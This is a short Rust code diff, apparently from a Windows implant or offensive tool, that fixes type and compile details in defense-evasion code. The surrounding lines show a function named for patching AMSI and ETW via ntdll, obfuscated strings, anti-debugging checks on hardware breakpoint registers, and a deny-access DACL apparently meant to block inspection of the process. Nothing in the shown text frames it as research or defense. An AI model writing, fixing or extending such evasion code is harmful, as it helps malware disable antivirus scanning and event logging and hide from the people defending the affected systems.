@@ -7,7 +7,7 @@ use windows::Win32::System::Registry::{RegOpenKeyExA, RegQueryValueExA, RegClose
 use windows::Win32::Security::{ACL, PROTECTED_DACL_SECURITY_INFORMATION};
 use windows::Win32::Security::Authorization::{
     BuildExplicitAccessWithNameW, SetEntriesInAclW, SetSecurityInfo,
-    SE_KERNEL_OBJECT, EXPLICIT_ACCESS_W, DENY_ACCESS, NO_INHERITANCE,
+    SE_KERNEL_OBJECT, EXPLICIT_ACCESS_W, DENY_ACCESS,
 };
 use windows::core::{w, PCSTR};
 use obfstr::obfstr;
@@ -15,6 +15,7 @@ use std::ffi::CString;
 
 const ACCESS_DENY_MASK: u32 = 0x0001 | 0x0800 | 0x0020 | 0x0002;
 const CONTEXT_DEBUG_REGS: u32 = 0x00010000 | 0x00000010;
+const NO_INHERITANCE: u32 = 0;
 
 pub unsafe fn patch_amsi_etw() {
     if let Ok(ntdll) = GetModuleHandleA(PCSTR(obfstr!("ntdll.dll").as_ptr() as *const u8)) {
@@ -71,7 +72,7 @@ fn peb_being_debugged() -> bool { false }
 fn hw_breakpoints_present() -> bool {
     unsafe {
         let mut ctx = CONTEXT::default();
-        ctx.ContextFlags = CONTEXT_DEBUG_REGS;
+        ctx.ContextFlags = windows::Win32::System::Diagnostics::Debug::CONTEXT_FLAGS(CONTEXT_DEBUG_REGS);
         if GetThreadContext(GetCurrentThread(), &mut ctx).is_err() { return false; }
         ctx.Dr0 != 0 || ctx.Dr1 != 0 || ctx.Dr2 != 0 || ctx.Dr3 != 0
     }
